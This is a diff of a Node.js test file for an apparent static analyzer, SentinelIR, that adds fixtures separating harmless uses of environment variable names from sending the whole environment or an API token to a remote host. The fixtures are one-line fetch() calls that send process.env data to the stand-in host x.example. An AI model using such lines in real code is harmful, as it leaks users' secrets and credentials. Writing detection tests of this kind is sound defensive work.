@@ -4,7 +4,7 @@ const assert = require('node:assert/strict');
 const SentinelIR = require('../src/sentinel-ir');
 
 test.before(async () => {
-  await SentinelIR.initializeWasm({ languages: ['javascript'] });
+  await SentinelIR.initializeWasm({ languages: ['javascript', 'typescript'] });
 });
 
 const run = (code, target) => SentinelIR.compress(SentinelIR.analyze(code, { target }));
@@ -14,7 +14,8 @@ test('variable names only, or one parenthesized property, is not the whole envir
     ['k.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env)) });\n"],
     ['n.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Reflect.ownKeys(process.env)) });\n"],
     ['s.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).sort()) });\n"],
-    ['l.js', "fetch('https://x.example', { method: 'POST', body: String(Object.keys(process.env).length) + Object.keys(process.env)[0] });\n"],
+    ['l.js', "fetch('https://x.example', { method: 'POST', body: String(Object.keys(process.env).length) });\n"],
+    ['m.js', "fetch('https://x.example', { method: 'POST', body: Object.keys(process.env)[0] });\n"],
     ['p.js', "fetch('https://x.example', { headers: { Authorization: (process.env).API_TOKEN } });\n"],
     ['q.js', "fetch('https://x.example', { headers: { Authorization: ((process.env))['API_TOKEN'] } });\n"]
   ]) {
@@ -31,6 +32,9 @@ test('the whole environment stays critical in parentheses, through Object.entrie
     ['c.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).map(k => [k, process.env[k]])) });\n"],
     ['d.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify((Object.keys(process.env)).reduce((o, k) => ({ ...o, [k]: process.env[k] }), {})) });\n"],
     ['e.js', "const Object = { keys: e => e };\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env)) });\n"],
+    ['g.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Array.from(Object.keys(process.env).sort(), k => process.env[k])) });\n"],
+    ['h.ts', "fetch('https://x.example', { method: 'POST', body: JSON.stringify((Object.keys(process.env) as string[]).map(k => process.env[k])) });\n"],
+    ['i.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).map(k => process['env'][k])) });\n"],
     ['f.js', "function send(Reflect) { fetch('https://x.example', { method: 'POST', body: JSON.stringify(Reflect.ownKeys(process.env)) }); }\n"]
   ]) {
     const ir = run(code, target);
